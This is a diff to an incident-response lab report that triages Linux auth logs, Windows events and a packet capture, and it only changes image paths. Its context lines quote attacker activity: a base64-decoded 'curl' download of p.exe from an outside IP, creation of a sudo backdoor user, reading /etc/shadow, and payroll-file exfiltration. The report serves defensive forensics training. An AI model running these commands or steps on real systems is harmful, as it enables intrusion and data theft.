@@ -46,7 +46,7 @@ grep "198.51.100.23" auth.log
 * **Privilege Escalation & Persistence:** Within two minutes, `backup_svc` used `sudo` as `root` to create a backdoor user (`sys_maint`) with an interactive bash shell, add it to the `sudo` group, and read `/etc/shadow` to harvest local password hashes for offline cracking.
 * **Noise Filtering:** A second external IP (`198[.]51[.]100[.]23`) generated a single failed attempt against invalid user `oracle` at `02:14:25`. Classified as opportunistic internet scanning noise unrelated to the compromise.
 
-![Linux Auth Log Triage](./evidence/01-linux-auth-triage.png)
+![Linux Auth Log Triage](./lab03-triage/01-linux-auth-triage.png)
 
 ---
 
@@ -64,7 +64,7 @@ echo "Y3VybCBodHRwOi8vMjAzLjAuMTEzLjU0L3AuZXhl" | base64 -d
 curl [http://203.0.113.54/p.exe](http://203.0.113.54/p.exe)
 ```
 
-![Windows Event Log Triage](./evidence/02-windows-events-triage.png)
+![Windows Event Log Triage](./lab03-triage/02-windows-events-triage.png)
 
 ---
 
@@ -77,7 +77,7 @@ Inspecting `incident_traffic.pcap` with display filter `ip.addr == 203.0.113.54 
    * **Exfiltrated Metadata / File:** `host=SRV-WIN-FILE01&user=backup_svc&file=finance_payroll_2026.xlsx&status=staged`
    * **C2 Confirmation:** `HTTP/1.1 200 OK` — `UPLOAD_ACCEPTED`
 
-![Wireshark TCP Stream Exfiltration](./evidence/03-wireshark-c2-stream.png)
+![Wireshark TCP Stream Exfiltration](./lab03-triage/03-wireshark-c2-stream.png)
 
 ---
 
